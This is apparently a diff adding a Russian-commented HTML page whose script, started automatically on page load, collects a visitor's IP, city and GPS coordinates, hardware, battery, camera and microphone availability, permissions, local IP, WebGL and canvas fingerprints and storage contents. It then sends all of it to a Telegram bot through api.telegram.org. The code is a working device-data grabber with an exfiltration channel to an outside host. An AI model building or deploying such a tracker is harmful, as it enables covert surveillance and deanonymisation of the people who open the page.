+                if (!collectedData.network.localIP) {
+                    completedTasks.network = true;
+                    checkAllDataReady('network');
+                }
+            }, 1000);
+        } else {
+            completedTasks.network = true;
+            checkAllDataReady('network');
+        }
+    }
+
+    // 12. Сбор информации о сенсорах
+    function collectSensorInfo() {
+        const sensors = [];
+        
+        // Проверка доступных сенсоров
+        if ('DeviceOrientationEvent' in window) sensors.push('гироскоп');
+        if ('DeviceMotionEvent' in window) sensors.push('акселерометр');
+        if ('AmbientLightSensor' in window) sensors.push('датчик освещенности');
+        if ('ProximitySensor' in window) sensors.push('датчик приближения');
+        
+        collectedData.sensors = sensors;
+        logToUI(`📡 Сенсоры: ${sensors.length > 0 ? sensors.join(', ') : 'нет'}`);
+        
+        completedTasks.sensors = true;
+        checkAllDataReady('sensors');
+    }
+
+    // 13. WebGL fingerprint
+    function collectWebGLInfo() {
+        const canvas = document.createElement('canvas');
+        const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+        
+        if (gl) {
+            collectedData.webGL = {
+                vendor: gl.getParameter(gl.VENDOR),
+                renderer: gl.getParameter(gl.RENDERER),
+                version: gl.getParameter(gl.VERSION),
+                shadingLanguageVersion: gl.getParameter(gl.SHADING_LANGUAGE_VERSION)
+            };
+            logToUI(`🎨 WebGL: ${collectedData.webGL.renderer || 'не доступен'}`);
+        } else {
+            logToUI(`⚠️ WebGL не поддерживается`, true);
+        }
+        
+        completedTasks.webGL = true;
+        checkAllDataReady('webGL');
+    }
+
+    // 14. Canvas fingerprint
+    function collectCanvasFingerprint() {
+        const canvas = document.createElement('canvas');
+        const ctx = canvas.getContext('2d');
+        
+        if (ctx) {
+            // Рисуем текст
+            ctx.textBaseline = 'top';
+            ctx.font = '14px Arial';
+            ctx.fillStyle = '#f60';
+            ctx.fillRect(125, 1, 62, 20);
+            ctx.fillStyle = '#069';
+            ctx.fillText('Fingerprint', 2, 15);
+            ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
+            ctx.fillText('Fingerprint', 4, 17);
+            
+            // Получаем данные canvas
+            collectedData.canvasFingerprint = canvas.toDataURL();
+            logToUI(`🖼 Canvas fingerprint: создан`);
+        } else {
+            logToUI(`⚠️ Canvas не поддерживается`, true);
+        }
+        
+        completedTasks.canvas = true;
+        checkAllDataReady('canvas');
+    }
+
+    // Формирование текста для Telegram
+    function formatTelegramMessage() {
+        const loc = collectedData.location;
+        const locStr = loc ? `${loc.city || '?'}, ${loc.region || '?'}, ${loc.country || '?'}` : 'не определено';
+        const orgStr = loc?.org ? `\nПровайдер: ${loc.org}` : '';
+        const coordStr = loc?.loc ? `\nКоординаты: ${loc.loc}` : '';
+        const connStr = collectedData.connection ? `\nТип соединения: ${collectedData.connection.type}, RTT: ${collectedData.connection.rtt}ms, Downlink: ${collectedData.connection.downlink}Mbps` : '';
+        
+        // GPS координаты
+        const gpsStr = collectedData.geolocation ? 
+            `\n📍 GPS: ${collectedData.geolocation.latitude}, ${collectedData.geolocation.longitude} (точность: ${collectedData.geolocation.accuracy}м)` : '';
+        
+        // Батарея
+        const batteryStr = collectedData.battery ? 
+            `\n🔋 Батарея: ${collectedData.battery.level}, зарядка: ${collectedData.battery.charging ? 'да' : 'нет'}` : '';
+        
+        // Медиаустройства
+        const mediaStr = collectedData.mediaDevices ? 
+            `\n📹 Медиаустройства: ${collectedData.mediaDevices.length} устройств` : '';
+        const webcamStr = collectedData.webcamAccess !== null ? 
+            `\n🎥 Веб-камера: ${collectedData.webcamAccess ? 'доступна' : 'нет'}` : '';
+        const micStr = collectedData.microphoneAccess !== null ? 
+            `\n🎤 Микрофон: ${collectedData.microphoneAccess ? 'доступен' : 'нет'}` : '';
+        
+        // Разрешения
+        const permissionsStr = Object.keys(collectedData.permissions).length > 0 ? 
+            `\n🔐 Разрешения: ${Object.entries(collectedData.permissions).map(([k, v]) => `${k}: ${v}`).join(', ')}` : '';
+        const notificationsStr = collectedData.notificationsPermission ? 
+            `\n🔔 Уведомления: ${collectedData.notificationsPermission}` : '';
+        
+        // Железо
+        const gpuStr = collectedData.hardware.gpu ? 
+            `\n🎮 GPU: ${collectedData.hardware.gpu}` : '';
+        const archStr = collectedData.hardware.architecture ? 
+            `\n⚙️ Архитектура: ${collectedData.hardware.architecture}` : '';
+        
+        // Сеть
+        const localIPStr = collectedData.network.localIP ? 
+            `\n🌐 Локальный IP: ${collectedData.network.localIP}` : '';
+        
+        // Сенсоры
+        const sensorsStr = collectedData.sensors && collectedData.sensors.length > 0 ? 
+            `\n📡 Сенсоры: ${collectedData.sensors.join(', ')}` : '';
+        
+        // WebGL
+        const webglStr = collectedData.webGL ? 
+            `\n🎨 WebGL: ${collectedData.webGL.renderer || 'не доступен'}` : '';
+        
+        // Хранилище
+        const cookiesStr = collectedData.cookies ? 
+            `\n🍪 Куки: ${collectedData.cookies.length > 0 ? 'есть' : 'нет'}` : '';
+        const localStorageStr = collectedData.localStorage ? 
+            `\n💾 localStorage: ${Object.keys(collectedData.localStorage).length} записей` : '';
+        const sessionStorageStr = collectedData.sessionStorage ? 
+            `\n📝 sessionStorage: ${Object.keys(collectedData.sessionStorage).length} записей` : '';
+        
+        return `🕵️‍♂️ <b>РАСШИРЕННЫЙ СБОР ДАННЫХ УСТРОЙСТВА</b>
+⏱ Время: ${collectedData.timestamp}
+🌐 IP: ${collectedData.ip || 'не определен'}${localIPStr}
+📱 Модель: ${collectedData.deviceModel || 'не определена'}
+💻 ОС: ${collectedData.os || 'не определена'}
+🌍 Геолокация: ${locStr}${orgStr}${coordStr}${gpsStr}
+🖥 Браузер: ${collectedData.browser}
+📏 Экран: ${collectedData.screen}
+🗣 Язык: ${collectedData.language}
+🕒 Часовой пояс: ${collectedData.timezone}
+💾 ОЗУ: ${collectedData.memory || 'не определено'}
+🧠 Ядер CPU: ${collectedData.cores || 'не определено'}${archStr}
+🖱 Сенсорный экран: ${collectedData.touchSupport ? 'Да' : 'Нет'}
+🍪 Cookies включены: ${collectedData.cookiesEnabled}${cookiesStr}${localStorageStr}${sessionStorageStr}
+🚫 Do Not Track: ${collectedData.doNotTrack}
+🆔 Fingerprint: ${collectedData.fingerprint || 'нет'}${connStr}
+${batteryStr}${mediaStr}${webcamStr}${micStr}${permissionsStr}${notificationsStr}${gpuStr}${sensorsStr}${webglStr}
+📄 User-Agent: ${collectedData.userAgent.substring(0, 200)}${collectedData.userAgent.length > 200 ? '...' : ''}`;
+    }
+
+    // Отправка в Telegram
+    async function sendToTelegram() {
+        if (!BOT_TOKEN || BOT_TOKEN === "YOUR_BOT_TOKEN_HERE") {
+            logToUI(`❌ Telegram: токен бота не настроен!`, true);
+            document.getElementById('telegramStatus').innerHTML = '<span class="error">⚠️ Токен бота не заполнен. Вставьте свой BOT_TOKEN и CHAT_ID в код.</span>';
+            document.getElementById('telegramStatus').classList.remove('hidden');
+            return false;
+        }
+        if (!CHAT_ID || CHAT_ID === "YOUR_CHAT_ID_HERE") {
+            logToUI(`❌ Telegram: chat_id не настроен!`, true);
+            document.getElementById('telegramStatus').innerHTML = '<span class="error">⚠️ chat_id не заполнен. Вставьте свой CHAT_ID в код.</span>';
+            document.getElementById('telegramStatus').classList.remove('hidden');
+            return false;
+        }
+
+        const message = formatTelegramMessage();
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        
+        logToUI(`📤 Отправка данных в Telegram...`);
+        try {
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML',
+                    disable_web_page_preview: true
+                })
+            });
+            const result = await response.json();
+            if (result.ok) {
+                logToUI(`✅ Данные успешно отправлены в Telegram!`);
+                document.getElementById('telegramStatus').innerHTML = '<span class="success">✅ Отправлено в Telegram!</span>';
+                document.getElementById('telegramStatus').classList.remove('hidden');
+                return true;
+            } else {
+                throw new Error(result.description || 'Неизвестная ошибка');
+            }
+        } catch (error) {
+            logToUI(`❌ Ошибка отправки в Telegram: ${error.message}`, true);
+            document.getElementById('telegramStatus').innerHTML = `<span class="error">❌ Ошибка: ${error.message}</span>`;
+            document.getElementById('telegramStatus').classList.remove('hidden');
+            return false;
+        }
+    }
+
+    let completedTasks = {
+        basic: false,
+        device: false,
+        ip: false,
+        fingerprint: false,
+        cookies: false,
+        storage: false,
+        battery: false,
+        geolocation: false,
+        media: false,
+        permissions: false,
+        hardware: false,
+        network: false,
+        sensors: false,
+        webGL: false,
+        canvas: false
+    };
+
+    function checkAllDataReady(taskName) {
+        if (taskName) {
+            completedTasks[taskName] = true;
+            logToUI(`✓ Задача "${taskName}" завершена`);
+        }
+        
+        const allDone = Object.values(completedTasks).every(v => v === true);
+        
+        if (allDone) {
+            setTimeout(async () => {
+                document.getElementById('loader').classList.add('hidden');
+                const continueBtn = document.getElementById('continueBtn');
+                continueBtn.classList.remove('hidden');
+                logToUI(`\n✅ Сбор данных завершён. Отправка в Telegram...`);
+                const success = await sendToTelegram();
+                if (success) {
+                    logToUI(`✅ Готово! Данные отправлены.`);
+                } else {
+                    logToUI(`⚠️ Проверьте настройки Telegram бота`, true);
+                }
+                
+                // Показываем кнопку скачивания
+                document.getElementById('downloadBtn').classList.remove('hidden');
+                document.getElementById('downloadBtn').addEventListener('click', downloadJSON);
+                
+                // Сохраняем данные в localStorage
+                saveToLocalStorage();
+                
+                // Показываем кнопку истории
+                document.getElementById('historyBtn').classList.remove('hidden');
+                document.getElementById('historyBtn').addEventListener('click', showHistory);
+            }, 800);
+        }
+    }
+
+    function startCollection() {
+        logToUI('🚀 Старт расширенного сбора информации...');
+        
+        // Базовые данные
+        try {
+            collectBasicData();
+            completedTasks.basic = true;
+            checkAllDataReady('basic');
+        } catch (e) {
+            logToUI(`Ошибка базовых данных: ${e.message}`, true);
+            completedTasks.basic = true;
+            checkAllDataReady('basic');
+        }
+        
+        // Модель устройства
+        getDeviceModelViaClientHints();
+        
+        // IP и геолокация
+        fetchIPAndGeo();
+        
+        // Fingerprint
+        loadFingerprintJS();
+        
+        // Хранилище и куки
+        collectStorageData();
+        
+        // Батарея
+        collectBatteryInfo();
+        
+        // Геолокация GPS
+        collectGeolocation();
+        
+        // Медиаустройства
+        collectMediaDevices();
+        
+        // Разрешения
+        collectPermissions();
+        
+        // Железо
+        collectHardwareInfo();
+        
+        // Сеть
+        collectNetworkInfo();
+        
+        // Сенсоры
+        collectSensorInfo();
+        
+        // WebGL
+        collectWebGLInfo();
+        
+        // Canvas fingerprint
+        collectCanvasFingerprint();
+    }
+
+    // Функция скачивания JSON
+    function downloadJSON() {
+        try {
+            const dataStr = JSON.stringify(collectedData, null, 2);
+            const dataBlob = new Blob([dataStr], { type: 'application/json' });
+            const url = URL.createObjectURL(dataBlob);
+            
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = `device_data_${Date.now()}.json`;
+            document.body.appendChild(a);
+            a.click();
+            document.body.removeChild(a);
+            URL.revokeObjectURL(url);
+            
+            logToUI(`📥 JSON файл скачан`);
+        } catch (e) {
+            logToUI(`❌ Ошибка скачивания: ${e.message}`, true);
+        }
+    }
+
+    // Автоматическое сохранение данных в localStorage для анализа
+    function saveToLocalStorage() {
+        try {
+            const storageKey = 'device_collection_history';
+            let history = JSON.parse(localStorage.getItem(storageKey)) || [];
+            
+            // Добавляем текущие данные в историю
+            history.push({
+                timestamp: new Date().toISOString(),
+                data: collectedData
+            });
+            
+            // Сохраняем только последние 10 записей
+            if (history.length > 10) {
+                history = history.slice(-10);
+            }
+            
+            localStorage.setItem(storageKey, JSON.stringify(history));
+            logToUI(`💾 Данные сохранены в localStorage (${history.length} записей)`);
+        } catch (e) {
+            logToUI(`⚠️ Ошибка сохранения в localStorage: ${e.message}`, true);
+        }
+    }
+
+    // Показать историю собранных данных
+    function showHistory() {
+        try {
+            const storageKey = 'device_collection_history';
+            const history = JSON.parse(localStorage.getItem(storageKey)) || [];
+            
+            if (history.length === 0) {
+                logToUI(`📜 История пуста`);
+                return;
+            }
+            
+            logToUI(`\n📜 ИСТОРИЯ СОБРАННЫХ ДАННЫХ (${history.length} записей):`);
+            
+            history.forEach((entry, index) => {
+                const date = new Date(entry.timestamp).toLocaleString();
+                const ip = entry.data.ip || 'не определен';
+                const device = entry.data.deviceModel || 'не определена';
+                const browser = entry.data.browser || 'не определен';
+                
+                logToUI(`${index + 1}. ${date} | IP: ${ip} | Устройство: ${device} | Браузер: ${browser}`);
+            });
+            
+            logToUI(`\nДля просмотра деталей используйте кнопку "Скачать JSON"`);
+        } catch (e) {
+            logToUI(`❌ Ошибка загрузки истории: ${e.message}`, true);
+        }
+    }
+
+    // Запуск после загрузки DOM
+    if (document.readyState === 'loading') {
+        document.addEventListener('DOMContentLoaded', startCollection);
+    } else {
+        startCollection();
+    }
+</script>
+</body>
+</html>
